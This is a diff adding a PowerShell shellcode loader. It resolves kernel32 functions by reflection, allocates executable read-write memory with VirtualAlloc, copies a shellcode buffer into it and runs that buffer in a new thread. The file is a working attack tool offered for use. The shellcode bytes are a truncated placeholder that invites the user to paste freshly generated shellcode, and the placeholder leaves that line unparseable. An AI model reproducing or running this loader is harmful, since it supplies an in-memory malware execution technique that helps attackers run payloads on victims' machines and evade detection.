@@ -1,0 +1,80 @@
+# Define LookupFunc to find function addresses dynamically
+function LookupFunc {
+    param (
+        [string] $moduleName,
+        [string] $functionName
+    )
+
+    $assem = ([AppDomain]::CurrentDomain.GetAssemblies() |
+        Where-Object { $_.GlobalAssemblyCache -and $_.Location.Split('\')[-1] -eq 'System.dll' } |
+        Select-Object -First 1).GetType('Microsoft.Win32.UnsafeNativeMethods')
+
+    $tmp = @()
+    $assem.GetMethods() | ForEach-Object {
+        if ($_.Name -eq "GetProcAddress") {
+            $tmp += $_
+        }
+    }
+
+    $getModuleHandle = $assem.GetMethod('GetModuleHandle')
+    $moduleHandle = $getModuleHandle.Invoke($null, @($moduleName))
+    return $tmp[0].Invoke($null, @($moduleHandle, $functionName))
+}
+
+# Define getDelegateType to dynamically create delegate types for Win32 calls
+function getDelegateType {
+    param (
+        [Parameter(Position=0,Mandatory=$true)][Type[]] $func,
+        [Parameter(Position=1)][Type] $delType = [Void]
+    )
+
+    $type = [AppDomain]::CurrentDomain.DefineDynamicAssembly(
+        (New-Object System.Reflection.AssemblyName('ReflectedDelegate')),
+        [System.Reflection.Emit.AssemblyBuilderAccess]::Run
+    ).DefineDynamicModule('InMemoryModule', $false).DefineType(
+        'MyDelegateType',
+        'Class, Public, Sealed, AnsiClass, AutoClass',
+        [System.MulticastDelegate]
+    )
+
+    $ctorBuilder = $type.DefineConstructor(
+        'RTSpecialName, HideBySig, Public',
+        [System.Reflection.CallingConventions]::Standard,
+        $func
+    )
+    $ctorBuilder.SetImplementationFlags('Runtime, Managed')
+
+    $methodBuilder = $type.DefineMethod(
+        'Invoke',
+        'Public, HideBySig, NewSlot, Virtual',
+        $delType,
+        $func
+    )
+    $methodBuilder.SetImplementationFlags('Runtime, Managed')
+
+    return $type.CreateType()
+}
+
+# Allocate executable memory
+$lpMem = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer(
+    (LookupFunc kernel32.dll VirtualAlloc),
+    (getDelegateType @([IntPtr], [UInt32], [UInt32], [UInt32]) ([IntPtr]))
+).Invoke([IntPtr]::Zero, 0x1000, 0x3000, 0x40)  # MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE
+
+# Define your shellcode bytes here (example shellcode truncated)
+[Byte[]] $buf = // 0xfc,0x48,0x83,0xe4,0xf0,0x // paste your newly genrated shellcode here //
+
+# Copy shellcode into allocated memory
+[System.Runtime.InteropServices.Marshal]::Copy($buf, 0, $lpMem, $buf.Length)
+
+# Create a thread that will execute the shellcode
+$hThread = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer(
+    (LookupFunc kernel32.dll CreateThread),
+    (getDelegateType @([IntPtr], [UInt32], [IntPtr], [IntPtr], [UInt32], [IntPtr]) ([IntPtr]))
+).Invoke([IntPtr]::Zero, 0, $lpMem, [IntPtr]::Zero, 0, [IntPtr]::Zero)
+
+# Wait indefinitely for the thread to finish
+[System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer(
+    (LookupFunc kernel32.dll WaitForSingleObject),
+    (getDelegateType @([IntPtr], [Int32]) ([Int32]))
+).Invoke($hThread, 0xFFFFFFFF)  # INFINITE
